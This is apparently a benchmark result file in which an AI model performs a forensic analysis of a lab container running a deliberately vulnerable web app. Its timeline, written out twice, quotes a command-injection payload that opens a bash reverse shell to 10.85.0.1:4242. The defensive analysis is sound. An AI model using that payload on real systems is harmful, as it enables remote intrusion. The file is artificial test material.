@@ -1,0 +1,89 @@
+{
+  "run_id": "s2-001",
+  "model_name": "gpt-5.5",
+  "model_config": {
+    "name": "gpt-5.5",
+    "provider": "openai",
+    "model": "gpt-5.5",
+    "max_tokens": 8000,
+    "params": {
+      "max_completion_tokens": 8000,
+      "reasoning_effort": "high",
+      "seed": 42
+    },
+    "enabled": true
+  },
+  "resolved_model": "gpt-5.5-2026-04-23",
+  "rep": 1,
+  "prompt_version": "v1",
+  "prompt_sha256": "7b8251b0baf257bbc1033b26f332b811f03b14d39994d1b61934bc088e0dcf66",
+  "started_at": "2026-11-16T09:26:27.553532+00:00",
+  "latency_s": 55.204,
+  "stop_reason": "stop",
+  "usage": {
+    "completion_tokens": 4282,
+    "prompt_tokens": 24166,
+    "total_tokens": 28448,
+    "completion_tokens_details": {
+      "accepted_prediction_tokens": 0,
+      "audio_tokens": 0,
+      "reasoning_tokens": 3583,
+      "rejected_prediction_tokens": 0,
+      "text_tokens": null
+    },
+    "prompt_tokens_details": {
+      "audio_tokens": 0,
+      "cache_write_tokens": null,
+      "cached_tokens": 0,
+      "image_tokens": null,
+      "text_tokens": null
+    }
+  },
+  "error": null,
+  "output_text": "{\"assessment\":{\"malicious_activity\":true,\"confidence\":\"high\",\"rationale\":\"The evidence shows exploitation of a web parameter to execute a bash reverse shell to 10.85.0.1:4242, followed by interactive shell commands. This is supported by matching HTTP payloads, child shell processes, and established outbound TCP sockets.\"},\"timeline\":[{\"seq\":1,\"when\":\"snapshot 1\",\"event\":\"The container was running the DSVW Python web application as PID 1 and listening on TCP port 65412.\",\"evidence_refs\":[\"snap001/proc\",\"snap001/sockets\"]},{\"seq\":2,\"when\":\"snapshot 4\",\"event\":\"A client at 10.85.0.1 queried the vulnerable web app with GET /?id=1, which returned the admin user row shortly before the shell activity.\",\"evidence_refs\":[\"snap004/mem\"]},{\"seq\":3,\"when\":\"snapshot 4\",\"event\":\"The web app received a command-injection style request for /?domain=x;bash -c \\\"bash -i >& /dev/tcp/10.85.0.1/4242 0>&1\\\" from curl.\",\"evidence_refs\":[\"snap004/mem\"]},{\"seq\":4,\"when\":\"snapshot 4\",\"event\":\"After the injection request, PID 1 spawned /bin/sh, bash -c, and an interactive bash process executing the reverse-shell command.\",\"evidence_refs\":[\"snap003/proc\",\"snap004/proc\"]},{\"seq\":5,\"when\":\"snapshot 4\",\"event\":\"The interactive bash process established an outbound TCP connection from 10.85.0.24:57068 to 10.85.0.1:4242 for the reverse shell.\",\"evidence_refs\":[\"snap004/sockets\",\"snap004/files/12\"]},{\"seq\":6,\"when\":\"snapshot 6\",\"event\":\"Through the root shell prompt, the operator entered the id command.\",\"evidence_refs\":[\"snap006/mem\"]},{\"seq\":7,\"when\":\"snapshot 7\",\"event\":\"The operator entered uname -a from the root shell prompt.\",\"evidence_refs\":[\"snap007/mem\"]},{\"seq\":8,\"when\":\"snapshot 8\",\"event\":\"The operator launched repeated recursive filesystem listings with for n in 1 2 3 4 5; do ls -R -A / >/dev/null 2>&1; done, and a live ls -R -A / child process was captured.\",\"evidence_refs\":[\"snap008/mem\",\"snap008/proc\"]},{\"seq\":9,\"when\":\"snapshot 11\",\"event\":\"The reverse-shell TCP connection to 10.85.0.1:4242 moved to CLOSE_WAIT while the shell process tree was still present.\",\"evidence_refs\":[\"snap011/sockets\",\"snap011/proc\"]},{\"seq\":10,\"when\":\"snapshot 12\",\"event\":\"The shell processes and outbound connections were gone, leaving only the Python web service, and the web app logged the exploit request as a 200 response at 22:48:17.\",\"evidence_refs\":[\"snap012/proc\",\"snap012/sockets\",\"snap012/mem\"]}]}",
+  "provider_response": {
+    "id": "chatcmpl-EknGm71sB0ps34vL8MfBXzFd5Gsvw",
+    "choices": [
+      {
+        "finish_reason": "stop",
+        "index": 0,
+        "logprobs": null,
+        "message": {
+          "content": "{\"assessment\":{\"malicious_activity\":true,\"confidence\":\"high\",\"rationale\":\"The evidence shows exploitation of a web parameter to execute a bash reverse shell to 10.85.0.1:4242, followed by interactive shell commands. This is supported by matching HTTP payloads, child shell processes, and established outbound TCP sockets.\"},\"timeline\":[{\"seq\":1,\"when\":\"snapshot 1\",\"event\":\"The container was running the DSVW Python web application as PID 1 and listening on TCP port 65412.\",\"evidence_refs\":[\"snap001/proc\",\"snap001/sockets\"]},{\"seq\":2,\"when\":\"snapshot 4\",\"event\":\"A client at 10.85.0.1 queried the vulnerable web app with GET /?id=1, which returned the admin user row shortly before the shell activity.\",\"evidence_refs\":[\"snap004/mem\"]},{\"seq\":3,\"when\":\"snapshot 4\",\"event\":\"The web app received a command-injection style request for /?domain=x;bash -c \\\"bash -i >& /dev/tcp/10.85.0.1/4242 0>&1\\\" from curl.\",\"evidence_refs\":[\"snap004/mem\"]},{\"seq\":4,\"when\":\"snapshot 4\",\"event\":\"After the injection request, PID 1 spawned /bin/sh, bash -c, and an interactive bash process executing the reverse-shell command.\",\"evidence_refs\":[\"snap003/proc\",\"snap004/proc\"]},{\"seq\":5,\"when\":\"snapshot 4\",\"event\":\"The interactive bash process established an outbound TCP connection from 10.85.0.24:57068 to 10.85.0.1:4242 for the reverse shell.\",\"evidence_refs\":[\"snap004/sockets\",\"snap004/files/12\"]},{\"seq\":6,\"when\":\"snapshot 6\",\"event\":\"Through the root shell prompt, the operator entered the id command.\",\"evidence_refs\":[\"snap006/mem\"]},{\"seq\":7,\"when\":\"snapshot 7\",\"event\":\"The operator entered uname -a from the root shell prompt.\",\"evidence_refs\":[\"snap007/mem\"]},{\"seq\":8,\"when\":\"snapshot 8\",\"event\":\"The operator launched repeated recursive filesystem listings with for n in 1 2 3 4 5; do ls -R -A / >/dev/null 2>&1; done, and a live ls -R -A / child process was captured.\",\"evidence_refs\":[\"snap008/mem\",\"snap008/proc\"]},{\"seq\":9,\"when\":\"snapshot 11\",\"event\":\"The reverse-shell TCP connection to 10.85.0.1:4242 moved to CLOSE_WAIT while the shell process tree was still present.\",\"evidence_refs\":[\"snap011/sockets\",\"snap011/proc\"]},{\"seq\":10,\"when\":\"snapshot 12\",\"event\":\"The shell processes and outbound connections were gone, leaving only the Python web service, and the web app logged the exploit request as a 200 response at 22:48:17.\",\"evidence_refs\":[\"snap012/proc\",\"snap012/sockets\",\"snap012/mem\"]}]}",
+          "refusal": null,
+          "role": "assistant",
+          "annotations": [],
+          "audio": null,
+          "function_call": null,
+          "tool_calls": null
+        }
+      }
+    ],
+    "created": 1794821188,
+    "model": "gpt-5.5-2026-04-23",
+    "object": "chat.completion",
+    "metadata": null,
+    "moderation": null,
+    "service_tier": "default",
+    "system_fingerprint": null,
+    "usage": {
+      "completion_tokens": 4282,
+      "prompt_tokens": 24166,
+      "total_tokens": 28448,
+      "completion_tokens_details": {
+        "accepted_prediction_tokens": 0,
+        "audio_tokens": 0,
+        "reasoning_tokens": 3583,
+        "rejected_prediction_tokens": 0,
+        "text_tokens": null
+      },
+      "prompt_tokens_details": {
+        "audio_tokens": 0,
+        "cache_write_tokens": null,
+        "cached_tokens": 0,
+        "image_tokens": null,
+        "text_tokens": null
+      }
+    }
+  }
+}
